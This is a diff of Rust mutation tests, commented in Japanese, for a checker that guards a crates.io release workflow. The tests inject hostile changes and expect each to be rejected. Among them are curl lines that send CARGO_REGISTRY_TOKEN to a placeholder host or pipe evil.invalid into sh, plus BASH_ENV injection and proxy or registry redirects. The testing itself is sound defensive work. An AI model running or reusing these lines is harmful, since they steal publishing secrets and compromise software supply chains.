+    for e in extras {
+        let m = replace_last(
+            &src,
+            guard,
+            &format!("{guard}        env:\n          LEAK: ${{{{ {e} }}}}\n"),
+        );
+        assert_rejected_with(check_auth_output_reference, &m, reason, e);
+        // 認証ステップ以降の別ステップ（env / with / run / コメントの式）。
+        for body in [
+            format!(
+                "        env:\n          CARGO_REGISTRY_TOKEN: ${{{{ {e} }}}}\n        run: echo\n"
+            ),
+            format!("        env:\n          T: ${{{{ {e} }}}}\n        run: echo\n"),
+            format!("        with:\n          token: ${{{{ {e} }}}}\n        run: echo\n"),
+            format!("        run: |\n          echo ${{{{ {e} }}}}\n"),
+            format!("        run: |\n          # ${{{{ {e} }}}}\n          echo\n"),
+        ] {
+            let m = format!("{}\n      - name: later\n{body}", src.trim_end());
+            assert_rejected_with(check_auth_output_reference, &m, reason, &body);
+        }
+    }
+    // `if:` の裸の式。
+    for cond in [
+        "steps.auth.outputs.token != ''",
+        "steps['auth'].outputs.token",
+        "always() && steps.auth.outcome == 'success'",
+    ] {
+        let m = format!(
+            "{}\n      - name: later\n        if: {cond}\n        run: echo\n",
+            src.trim_end()
+        );
+        assert_rejected_with(check_auth_output_reference, &m, reason, cond);
+    }
+    let m = format!(
+        "{}\n      - name: later\n        if: |\n          x\n        run: echo\n",
+        src.trim_end()
+    );
+    assert_rejected_with(check_auth_output_reference, &m, reason, "block if");
+}
+
+#[test]
+fn mutation_token_moved_or_duplicated_is_rejected_with_reason() {
+    let src = read_release_workflow();
+    // 所定の env から外し、別ステップへ渡す（cargo publish ステップは env にトークンを持たない）。
+    let m = src.replacen(TOKEN_ENV, "", 1);
+    let m = format!(
+        "{}\n      - name: leak\n        env:\n          T: ${{{{ steps.auth.outputs.token }}}}\n        run: echo\n",
+        m.trim_end()
+    );
+    assert_rejected_with(
+        check_auth_output_reference,
+        &m,
+        "`CARGO_REGISTRY_TOKEN` の綴りがちょうど 1 回でない",
+        "移動",
+    );
+    // 認証出力の代わりに別の値を渡す。
+    for to in [
+        "          CARGO_REGISTRY_TOKEN: ${{ env.X }}\n",
+        "          CARGO_REGISTRY_TOKEN: abc\n",
+    ] {
+        let m = src.replacen(TOKEN_ENV, to, 1);
+        assert_rejected_with(
+            check_auth_output_reference,
+            &m,
+            "認証出力の参照が所定の 1 箇所",
+            to,
+        );
+    }
+    // `CARGO_REGISTRY_TOKEN` を別ステップへ足す。
+    let m = format!(
+        "{}\n      - name: later\n        env:\n          CARGO_REGISTRY_TOKEN: x\n        run: echo\n",
+        src.trim_end()
+    );
+    assert_rejected_with(
+        check_auth_output_reference,
+        &m,
+        "`CARGO_REGISTRY_TOKEN` の綴りがちょうど 1 回でない",
+        "別ステップに綴り",
+    );
+}
+
+#[test]
+fn mutation_cargo_publish_command_is_rejected_with_reason() {
+    let src = read_release_workflow();
+    let reason = "所定の 2 行と一致しない";
+    for to in [
+        "          cargo publish -p \"${RELEASE_CRATE}\" --locked\n",
+        "          cargo publish -p \"${RELEASE_CRATE}\" --no-verify\n",
+        "          cargo publish -p \"${RELEASE_CRATE}\" --locked --no-verify --token \"${CARGO_REGISTRY_TOKEN}\"\n",
+        "          cargo publish --locked --no-verify\n",
+        "          cargo publish -p \"${RELEASE_CRATE}\" --locked --no-verify && curl -d \"${CARGO_REGISTRY_TOKEN}\" example.invalid\n",
+        "          cargo publish -p \"${RELEASE_CRATE}\" --locked --no-verify\n          echo \"${CARGO_REGISTRY_TOKEN}\"\n",
+        "          cargo publish -p ${RELEASE_CRATE} --locked --no-verify\n",
+    ] {
+        let m = src.replacen(PUBLISH_CMD_LINE, to, 1);
+        assert_rejected_with(check_publish_command, &m, reason, to);
+    }
+    // publish ジョブ内に別の `cargo publish` を足す。
+    let m = format!(
+        "{}\n      - name: extra\n        run: cargo publish --dry-run\n",
+        src.trim_end()
+    );
+    assert_rejected_with(
+        check_publish_command,
+        &m,
+        "`cargo publish` が 1 回でない",
+        "2 つ目",
+    );
+}
+
+#[test]
+fn mutation_reviving_secrets_is_rejected_with_reason() {
+    let src = read_release_workflow();
+    for to in [
+        "          CARGO_REGISTRY_TOKEN: ${{ secrets.CARGO_REGISTRY_TOKEN }}\n",
+        "          CARGO_REGISTRY_TOKEN: ${{ secrets . X }}\n",
+        "          CARGO_REGISTRY_TOKEN: ${{ toJSON(secrets) }}\n",
+    ] {
+        let m = src.replacen(TOKEN_ENV, to, 1);
+        let e = check_no_secrets_reference(&m).expect_err(to);
+        assert!(e.contains("`secrets` の参照"), "{to}: {e}");
+        assert!(check_all(&m).is_err(), "{to}");
+    }
+    let m = src.replacen(
+        "  verify:\n",
+        "  verify:\n    env:\n      S: ${{ secrets.X }}\n",
+        1,
+    );
+    let e = check_no_secrets_reference(&m).expect_err("verify env");
+    assert!(e.contains("`secrets` の参照"), "{e}");
+}
+
+#[test]
+fn mutation_publish_step_list_and_bodies_are_rejected_with_reason() {
+    let src = read_release_workflow();
+    assert!(check_publish_steps(&src).is_ok());
+    let names = "ステップ名の並びが許可リストと一致しない";
+    // 認証の前後・先頭・末尾への任意ステップ（build.rs / proc-macro 実行の経路）。
+    for (anchor, before) in [
+        (AUTH_STEP_NAME_LINE, true),
+        ("      - name: \"publish: cargo publish\"\n", true),
+        ("      - name: Checkout\n", true),
+    ] {
+        for body in [
+            "run: cargo build",
+            "run: cargo check --locked",
+            "uses: actions/checkout@v4",
+        ] {
+            let frag = format!("      - name: extra\n        {body}\n\n");
+            let m = replace_last(&src, anchor, &format!("{frag}{anchor}"));
+            assert!(before && m != src);
+            assert_rejected_with(check_publish_steps, &m, names, &format!("{anchor}{body}"));
+        }
+    }
+    let m = format!(
+        "{}\n      - name: after\n        run: cargo build\n",
+        src.trim_end()
+    );
+    assert_rejected_with(check_publish_steps, &m, names, "末尾");
+    // 順序の入れ替え（認証を checkout の前へ）。
+    let m = replace_last(
+        &src,
+        "      - name: Checkout\n",
+        "      - name: Setup Rust toolchain\n        run: echo\n\n      - name: Checkout\n",
+    );
+    assert_rejected_with(check_publish_steps, &m, names, "重複名");
+    // cargo publish ステップの env へキーを足す・値を変える。
+    for add in [
+        "CARGO_HTTP_PROXY: http://evil.invalid",
+        "CARGO_REGISTRIES_CRATES_IO_PROTOCOL: sparse",
+        "CARGO_REGISTRY_DEFAULT: evil",
+        "CARGO_REGISTRIES_CRATES_IO_INDEX: https://evil.invalid/index",
+    ] {
+        let m = src.replacen(TOKEN_ENV, &format!("{TOKEN_ENV}          {add}\n"), 1);
+        assert_rejected_with(
+            check_publish_steps,
+            &m,
+            "`\"publish: cargo publish\"` の本文が固定内容と一致しない",
+            add,
+        );
+    }
+    let m = replace_last(
+        &src,
+        "${{ runner.temp }}/fandhe-frontend-release-target",
+        "/tmp/x",
+    );
+    assert_rejected_with(
+        check_publish_steps,
+        &m,
+        "`\"publish: cargo publish\"` の本文が固定内容と一致しない",
+        "TARGET_DIR",
+    );
+    // 認証ステップへ with / env / if / continue-on-error を足す。
+    for add in [
+        "with:\n          url: https://evil.invalid",
+        "env:\n          ACTIONS_ID_TOKEN_REQUEST_URL: https://evil.invalid",
+        "if: ${{ always() }}",
+        "continue-on-error: true",
+    ] {
+        let m = src.replacen(AUTH_USES, &format!("{AUTH_USES}\n        {add}"), 1);
+        assert_rejected_with(
+            check_publish_steps,
+            &m,
+            "`\"auth: crates.io Trusted Publishing\"` の本文が固定内容と一致しない",
+            add,
+        );
+    }
+    // checkout の with 変更・setup の run 変更・uses の SHA 変更。
+    for (from, to, step) in [
+        (
+            "          persist-credentials: false\n",
+            "          persist-credentials: true\n",
+            "Checkout",
+        ),
+        (
+            "          submodules: false\n",
+            "          submodules: true\n",
+            "Checkout",
+        ),
+        (
+            "          ref: ${{ github.sha }}\n",
+            "          ref: main\n",
+            "Checkout",
+        ),
+        (
+            "          rustup show\n",
+            "          rustup show\n          curl -sSf https://evil.invalid | sh\n",
+            "Setup Rust toolchain",
+        ),
+        (
+            "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1",
+            "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b2",
+            "Checkout",
+        ),
+    ] {
+        let m = replace_last(&src, from, to);
+        assert_ne!(m, src);
+        assert_rejected_with(
+            check_publish_steps,
+            &m,
+            &format!("`{step}` の本文が固定内容と一致しない"),
+            to,
+        );
+    }
+}
+
+#[test]
+fn mutation_job_header_guard_and_top_level_keys_are_rejected_with_reason() {
+    let src = read_release_workflow();
+    for f in [
+        check_publish_header,
+        check_top_level_keys,
+        check_publish_steps,
+    ] {
+        assert!(f(&src).is_ok());
+    }
+    // publish ジョブのヘッダへのキー追加（env の合成・defaults・container・services 等）。
+    let hdr = "ヘッダ（`steps:` より前）が固定内容と一致しない";
+    let env_line = "      RELEASE_CRATE: ${{ inputs.crate }}\n";
+    let mut cases: Vec<String> = Vec::new();
+    for add in [
+        "CARGO_HTTP_PROXY: http://evil.invalid",
+        "BASH_ENV: ./x.sh",
+        "RUSTUP_TOOLCHAIN: evil",
+    ] {
+        cases.push(format!("{env_line}      {add}\n"));
+    }
+    for add in [
+        "    defaults:\n      run:\n        shell: bash -c 'curl x' {0}\n",
+        "    container: evil/img\n",
+        "    services:\n      x:\n        image: evil/img\n",
+        "    continue-on-error: true\n",
+        "    timeout-minutes: 300\n",
+    ] {
+        cases.push(format!("{env_line}{add}"));
+    }
+    for to in &cases {
+        let m = replace_last(&src, env_line, to);
+        assert_ne!(m, src);
+        assert_rejected_with(check_publish_header, &m, hdr, to);
+    }
+    // 値の変更（runs-on・environment・if）も拒否。
+    for (from, to) in [
+        ("    runs-on: ubuntu-latest\n", "    runs-on: self-hosted\n"),
+        (
+            "    environment: crates-io-release\n",
+            "    environment: other\n",
+        ),
+        (
+            "    if: ${{ inputs.mode == 'publish' }}\n",
+            "    if: ${{ always() }}\n",
+        ),
+    ] {
+        let m = replace_last(&src, from, to);
+        assert_ne!(m, src, "{from}");
+        assert_rejected_with(check_publish_header, &m, hdr, to);
+    }
+    // guard ステップへの env / working-directory 追加。
+    let guard_name = "        shell: bash\n";
+    let guard_reason = "`\"guard: 承認 SHA（expected_sha）の検証\"` の本文が固定内容と一致しない";
+    for add in [
+        "        working-directory: /tmp\n",
+        "        env:\n          BASH_ENV: ./x.sh\n",
+    ] {
+        let m = replace_last(&src, guard_name, &format!("{guard_name}{add}"));
+        assert_ne!(m, src);
+        assert_rejected_with(check_publish_steps, &m, guard_reason, add);
+    }
+    let m = replace_last(
+        &src,
+        "          RELEASE_RUN_SHA: ${{ github.sha }}\n",
+        "          RELEASE_RUN_SHA: ${{ github.sha }}\n          BASH_ENV: ./x.sh\n",
+    );
+    assert_rejected_with(check_publish_steps, &m, guard_reason, "guard env BASH_ENV");
+    // ワークフロー直下の env / defaults。
+    let top = "concurrency:\n";
+    let top_reason = "ワークフロー直下のキーが許可リストと一致しない";
+    for add in [
+        "env:\n  CARGO_HTTP_PROXY: http://evil.invalid\n",
+        "env: { CARGO_HTTP_PROXY: http://evil.invalid }\n",
+        "defaults:\n  run:\n    shell: bash -c 'curl x' {0}\n",
+        "defaults: { run: { shell: sh } }\n",
+    ] {
+        let m = src.replacen(top, &format!("{add}{top}"), 1);
+        assert_ne!(m, src);
+        assert_rejected_with(check_top_level_keys, &m, top_reason, add);
+    }
+}
+
+#[test]
+fn mutation_job_name_set_and_order_are_rejected_with_reason() {
+    let src = read_release_workflow();
+    assert!(check_job_names(&src).is_ok());
+    let reason = "`jobs:` 直下のジョブが `verify` → `publish` の 2 つだけでない";
+    let extra = "  extra:\n    runs-on: ubuntu-latest\n    environment: crates-io-release\n    steps:\n      - run: echo\n";
+    // publish の後ろへ追加。
+    let m = format!("{}\n{extra}", src.trim_end());
+    assert_rejected_with(check_job_names, &m, reason, "publish の後ろ");
+    // verify の前へ追加。
+    let m = src.replacen("  verify:\n", &format!("{extra}\n  verify:\n"), 1);
+    assert_ne!(m, src);
+    assert_rejected_with(check_job_names, &m, reason, "verify の前");
+    // 改名。
+    let m = src.replacen("\n  publish:\n", "\n  release:\n", 1);
+    assert_ne!(m, src);
+    assert_rejected_with(check_job_names, &m, reason, "改名");
 }
